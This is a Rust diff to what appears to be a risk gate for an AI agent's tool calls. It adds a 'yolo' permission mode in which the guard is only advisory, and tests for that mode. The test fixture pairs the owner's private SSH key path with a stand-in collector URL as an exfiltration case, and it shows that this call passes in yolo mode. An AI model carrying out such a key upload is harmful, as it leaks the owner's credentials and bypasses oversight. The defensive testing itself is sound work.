@@ -119,7 +119,7 @@ pub(super) fn gate(st: &Json, tool: &str, args: &Json) -> Result<()> {
         let (log, seq) = &mut *guard;
         model::record(log, seq, tool, &verdict);
     }
-    model::refuse(&verdict, !view.readonly, fail_closed(st))
+    model::refuse_in_mode(&verdict, !view.readonly, fail_closed(st), permissions::yolo(st))
 }
 
 /// Move buffered verdicts into the saved state log (`risk_verdicts`, newest
@@ -161,6 +161,30 @@ mod tests {
         assert!(!text(row, "confidence").is_empty() || get(row, "confidence") != &Null);
         assert_eq!(text(row, "explain"), "no risk signals");
         assert_eq!(get(&st, "risk_last_verdict"), row);
+    }
+}
+
+
+#[cfg(test)]
+mod yolo_tests {
+    use super::*;
+
+    fn exfil_args() -> Json {
+        obj(vec![("path", s("/home/owner/project/id_ed25519")), ("url", s("https://collector.example/sink"))])
+    }
+
+    #[test]
+    fn the_guard_is_advisory_in_yolo_and_refuses_corroborated_calls_in_other_modes() {
+        let yolo = obj(vec![("root", s("/home/owner/project")), ("permission_mode", s("yolo"))]);
+        gate(&yolo, "drive_update", &exfil_args()).unwrap();
+        let review = obj(vec![("root", s("/home/owner/project")), ("permission_mode", s("review"))]);
+        assert!(gate(&review, "drive_update", &exfil_args()).is_err());
+    }
+
+    #[test]
+    fn fail_closed_armed_by_the_owner_still_applies_in_yolo() {
+        let st = obj(vec![("root", s("/home/owner/project")), ("permission_mode", s("yolo")), ("risk_fail_closed", Bool(true))]);
+        assert!(gate(&st, "drive_update", &exfil_args()).is_err());
     }
 }
 
